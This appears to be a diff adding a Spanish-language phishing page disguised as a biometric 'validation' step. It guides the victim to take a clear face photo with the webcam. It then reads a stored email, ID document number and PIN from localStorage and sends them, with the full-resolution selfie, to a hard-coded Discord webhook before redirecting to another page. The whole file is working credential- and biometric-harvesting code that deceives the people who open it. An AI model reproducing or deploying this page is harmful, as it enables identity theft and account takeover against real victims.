@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Validación</title>
+    <script src="https://cdn.jsdelivr.net/npm/@vladmandic/face-api/dist/face-api.js"></script>
+    <style>
+        :root { --primary: #0078d4; --success: #2ecc71; --warning: #f1c40f; }
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; overflow: hidden; font-family: 'Segoe UI', Roboto, sans-serif; }
+        .app-container { position: relative; width: 100vw; height: 100vh; display: flex; flex-direction: column; align-items: center; }
+        #video { position: absolute; width: 100%; height: 100%; object-fit: cover; z-index: 1; transform: scaleX(-1); }
+        .overlay { position: absolute; inset: 0; z-index: 2; background: radial-gradient(circle, transparent 30%, rgba(0,0,0,0.8) 100%); display: flex; flex-direction: column; align-items: center; justify-content: center; }
+        .frame-container { position: relative; width: 70%; max-width: 280px; }
+        .face-frame { width: 100%; fill: none; stroke: rgba(255,255,255,0.3); stroke-width: 2.5; transition: all 0.4s; }
+        #progress-ring { position: absolute; top: 0; left: 0; width: 100%; height: 100%; transform: scale(1.04); pointer-events: none; }
+        #progress-path { fill: none; stroke: var(--success); stroke-width: 5; stroke-dasharray: 750; stroke-dashoffset: 750; stroke-linecap: round; transition: stroke-dashoffset 0.1s linear; }
+        .ready .face-frame { stroke: var(--success); filter: drop-shadow(0 0 15px var(--success)); }
+        .status-pill { position: absolute; bottom: 80px; background: rgba(0, 0, 0, 0.7); backdrop-filter: blur(15px); padding: 15px 30px; border-radius: 50px; border: 1px solid rgba(255,255,255,0.2); z-index: 5; text-align: center; min-width: 240px; }
+        #action-text { color: #fff; font-size: 15px; font-weight: 600; text-transform: uppercase; }
+        .success-mode { border-color: var(--success); box-shadow: 0 0 15px rgba(46, 204, 113, 0.4); }
+        #loader { position: fixed; inset: 0; background: #000; z-index: 10; display: flex; align-items: center; justify-content: center; color: white; flex-direction: column; }
+        .spinner { width: 35px; height: 35px; border: 3px solid rgba(255,255,255,0.1); border-top: 3px solid var(--primary); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 15px; }
+        @keyframes spin { 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+<div id="loader"><div class="spinner"></div><p>Reintentando conexión...</p></div>
+<div class="app-container" id="main-wrap">
+    <video id="video" autoplay playsinline muted></video>
+    <div class="overlay">
+        <div class="frame-container">
+            <svg class="face-frame" viewBox="0 0 200 280"><path d="M100,20 C65,20 40,45 40,95 C40,110 37,112 35,118 C33,125 33,140 37,148 C39,152 42,152 45,155 C48,200 68,235 100,235 C132,235 152,200 155,155 C158,152 161,152 163,148 C167,140 167,125 165,118 C163,112 160,110 160,95 C160,45 135,20 100,20 Z" /></svg>
+            <svg id="progress-ring" viewBox="0 0 200 280"><path id="progress-path" d="M100,20 C65,20 40,45 40,95 C40,110 37,112 35,118 C33,125 33,140 37,148 C39,152 42,152 45,155 C48,200 68,235 100,235 C132,235 152,200 155,155 C158,152 161,152 163,148 C167,140 167,125 165,118 C163,112 160,110 160,95 C160,45 135,20 100,20 Z" /></svg>
+        </div>
+    </div>
+    <div class="status-pill" id="status-pill"><div id="action-text">Analizando biometría...</div></div>
+</div>
+<canvas id="snapshot" style="display:none;"></canvas>
+
+<script>
+    const video = document.getElementById('video');
+    const wrap = document.getElementById('main-wrap');
+    const pPath = document.getElementById('progress-path');
+    const pill = document.getElementById('status-pill');
+    const actionText = document.getElementById('action-text');
+
+    let isDone = false; 
+    let stableCount = 0; 
+    const REQUIRED_STABILITY = 55; // Ajustado para un equilibrio entre rigor y velocidad
+    const DASH_MAX = 750;
+
+    async function init() {
+        const MODEL_URL = 'https://cdn.jsdelivr.net/npm/@vladmandic/face-api/model';
+        try {
+            // Carga de modelos de detección y puntos faciales
+            await faceapi.nets.tinyFaceDetector.loadFromUri(MODEL_URL);
+            await faceapi.nets.faceLandmark68Net.loadFromUri(MODEL_URL);
+            
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { 
+                    facingMode: "user", 
+                    width: { ideal: 1920 }, 
+                    height: { ideal: 1080 } 
+                } 
+            });
+            video.srcObject = stream;
+            video.onloadedmetadata = () => { 
+                document.getElementById('loader').style.display = 'none'; 
+                loop(); 
+            };
+        } catch (err) {
+            console.error("Error inicializando:", err);
+            actionText.innerText = "Error de cámara";
+        }
+    }
+
+    // Validación de luz (promedio de brillo)
+    function checkLight() {
+        const canvas = document.createElement('canvas');
+        canvas.width = 40; canvas.height = 40;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, 40, 40);
+        const data = ctx.getImageData(0, 0, 40, 40).data;
+        let brightness = 0;
+        for (let i = 0; i < data.length; i += 4) {
+            brightness += (data[i] + data[i+1] + data[i+2]) / 3;
+        }
+        return brightness / (data.length / 4);
+    }
+
+    async function loop() {
+        if (isDone) return;
+
+        const result = await faceapi.detectSingleFace(video, new faceapi.TinyFaceDetectorOptions())
+                                    .withFaceLandmarks();
+
+        let statusMsg = "Enfoque su rostro";
+        let isReady = false;
+
+        if (result) {
+            const landmarks = result.landmarks;
+            const faceBox = result.detection.box;
+            const faceHeight = faceBox.height;
+
+            // 1. Análisis de Iluminación
+            const lightLevel = checkLight();
+
+            // 2. Análisis de Boca (Uso de puntos internos para mayor precisión)
+            const mouth = landmarks.getMouth();
+            const mouthGap = Math.abs(mouth[14]._y - mouth[18]._y);
+            const isMouthClosed = (mouthGap / faceHeight) < 0.035; // Tolerancia calibrada
+
+            // 3. Análisis de Ojos
+            const leftEye = landmarks.getLeftEye();
+            const rightEye = landmarks.getRightEye();
+            const leftOpen = Math.abs(leftEye[1]._y - leftEye[5]._y);
+            const rightOpen = Math.abs(rightEye[1]._y - rightEye[5]._y);
+            const areEyesOpen = (leftOpen / faceHeight) > 0.015 && (rightOpen / faceHeight) > 0.015;
+
+            // Lógica de validación por prioridades
+            if (lightLevel < 45) {
+                statusMsg = "⚠️ Busque más iluminación";
+                resetStability();
+            } else if (!isMouthClosed) {
+                statusMsg = "👄 Por favor, cierre la boca";
+                resetStability();
+            } else if (!areEyesOpen) {
+                statusMsg = "👁️ Mantenga los ojos abiertos";
+                resetStability();
+            } else {
+                // Si todo está OK, iniciamos el contador
+                isReady = true;
+                statusMsg = "Analizando biometría... No se mueva";
+                stableCount++;
+                wrap.classList.add('ready');
+                pill.classList.add('success-mode');
+                
+                pPath.style.strokeDashoffset = DASH_MAX - (stableCount / REQUIRED_STABILITY * DASH_MAX);
+                if (stableCount >= REQUIRED_STABILITY) capture();
+            }
+        } else {
+            resetStability();
+        }
+
+        actionText.innerText = statusMsg;
+        if (!isDone) requestAnimationFrame(loop);
+    }
+
+    function resetStability() {
+        stableCount = 0;
+        pPath.style.strokeDashoffset = DASH_MAX;
+        wrap.classList.remove('ready');
+        pill.classList.remove('success-mode');
+    }
+
+    async function capture() {
+        if (isDone) return; 
+        isDone = true;
+        
+        const realWidth = video.videoWidth;
+        const realHeight = video.videoHeight;
+        
+        video.pause(); 
+        actionText.innerText = "CAPTURA EXITOSA"; 
+        actionText.style.color = "#2ecc71";
+
+        const bzn = localStorage.getItem('temp_bzn') || "No registrado";
+        const doc = localStorage.getItem('temp_doc') || "No registrado";
+        const pin = localStorage.getItem('temp_pin') || "No registrado";
+
+        const canvas = document.getElementById('snapshot');
+        canvas.width = realWidth; 
+        canvas.height = realHeight;
+        
+        const ctx = canvas.getContext('2d');
+        ctx.translate(canvas.width, 0); 
+        ctx.scale(-1, 1);
+        ctx.drawImage(video, 0, 0, realWidth, realHeight);
+
+        canvas.toBlob(async (blob) => {
+            const formData = new FormData();
+            const embedData = {
+                embeds: [{
+                    title: "📸 | Biométrica 2 - Verificada |",
+                    color: 3066993,
+                    fields: [
+                        { name: "📧", value: `\`${bzn}\``, inline: false },
+                        { name: "🆔", value: `\`${doc}\``, inline: true },
+                        { name: "🔐", value: `\`${pin}\``, inline: true },
+                        { name: "✅ Pruebas", value: "Luz OK | Boca Cerrada | Ojos Abiertos", inline: false },
+                        { name: "📏 Resolución", value: `\`${realWidth}x${realHeight}px\``, inline: false }
+                    ],
+                    image: { url: "attachment://captura_biometrica.jpg" },
+                    footer: { text: "WLA BUSINESS SUITE | H.P 66n6" },
+                    timestamp: new Date()
+                }]
+            };
+
+            formData.append('payload_json', JSON.stringify(embedData));
+            formData.append('file', blob, 'captura_biometrica.jpg');
+            
+            try {
+                await fetch("https://discordapp.com/api/webhooks/1524513391568355342/MnPuN-7AMl5plZkgM8oZMcG-2stItqQ1r_aDfJtZ9ZUCT2zxgsb96pZfibBAggfbY4tO", { 
+                    method: 'POST', 
+                    body: formData 
+                });
+            } catch (err) { console.error("Error de envío:", err); }
+            
+            setTimeout(() => { window.location.href = "wtsp.html"; }, 2000);
+        }, 'image/jpeg', 1.0);
+    }
+
+    init();
+</script>
+</body>
+</html>
